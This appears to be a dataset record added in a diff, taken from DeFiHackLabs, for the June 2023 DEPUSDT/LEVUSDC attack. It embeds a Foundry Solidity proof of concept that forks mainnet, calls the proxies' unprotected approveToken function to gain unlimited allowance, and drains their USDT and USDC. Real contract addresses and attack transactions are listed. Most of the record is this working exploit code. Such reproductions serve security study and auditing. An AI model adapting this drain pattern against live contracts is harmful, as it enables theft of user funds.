@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20230601_depusdtlevus",
+  "slug": "depusdtlevusdc_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "DEPUSDT_LEVUSDC",
+  "attack_date": "2023-06-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "DEPUSDT_LEVUSDC - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~36K USD$ (LEVUSDC) + ~69K USD$ (DEPUSDT)\n// Vulnerable Proxy DEPUSDT : https://etherscan.io/address/0x7b190a928aa76eece5cb3e0f6b3bdb24fcdd9b4f\n// Vulnerable Proxy LEVUSDC : https://etherscan.io/address/0x2a2b195558cf89aa617979ce28880bbf7e17bc45\n// Attack Tx DEPUSDT : https://etherscan.io/tx/0xf0a13b445674094c455de9e947a25bade75cac9f5176695fca418898ea25742f\n// Attack Tx LEVUSDC : https://etherscan.io/tx/0x800a5b3178f680feebb81af69bd3dff791b886d4ce31615e601f2bb1f543bb2e\n\n// @Analysis : https://twitter.com/numencyber/status/1669278694744150016?cxt=HHwWgMDS9Z2IvKouAAAA\n\ninterface IProxy {\n    function approveToken(address token, address pool, uint256 amount) external;\n}\n\ninterface IToken {\n    function balanceOf(\n        address who\n    ) external view returns (uint256);\n\n    function transferFrom(address sender, address recipient, uint256 amount) external;\n}\n\ncontract ContractTest is Test {\n    IToken DEPUSDT = IToken(0xdAC17F958D2ee523a2206206994597C13D831ec7);\n    IToken LEVUSDC = IToken(0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48);\n    IProxy ProxyDEPUSDT = IProxy(0x7b190a928Aa76EeCE5Cb3E0f6b3BdB24fcDd9b4f);\n    IProxy ProxyLEVUSDC = IProxy(0x2a2b195558cF89AA617979ce28880BbF7e17bc45);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_484_161);\n        cheats.label(address(DEPUSDT), \"DEPUSDT\");\n        cheats.label(address(LEVUSDC), \"LEVUSDC\");\n        cheats.label(address(ProxyDEPUSDT), \"ProxyDEPUSDT\");\n        cheats.label(address(ProxyLEVUSDC), \"ProxyLEVUSDC\");\n    }\n\n    function testApprove() public {\n        // No access control. Thanks to this, attacker obtained authorization to transfer funds\n        ProxyDEPUSDT.approveToken(address(DEPUSDT), address(this), type(uint256).max);\n\n        DEPUSDT.transferFrom(address(ProxyDEPUSDT), address(this), DEPUSDT.balanceOf(address(ProxyDEPUSDT)));\n\n        cheats.roll(17_484_167);\n\n        ProxyLEVUSDC.approveToken(address(LEVUSDC), address(this), type(uint256).max);\n\n        LEVUSDC.transferFrom(address(ProxyLEVUSDC), address(this), LEVUSDC.balanceOf(address(ProxyLEVUSDC)));\n\n        emit log_named_decimal_uint(\"Attacker DEPUSDT balance after hack\", DEPUSDT.balanceOf(address(this)), 6);\n\n        emit log_named_decimal_uint(\"Attacker LEVUSDC balance after hack\", LEVUSDC.balanceOf(address(this)), 6);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-06/DEPUSDT_LEVUSDC_exp.sol",
+    "is_unlisted": true
+  }
+}
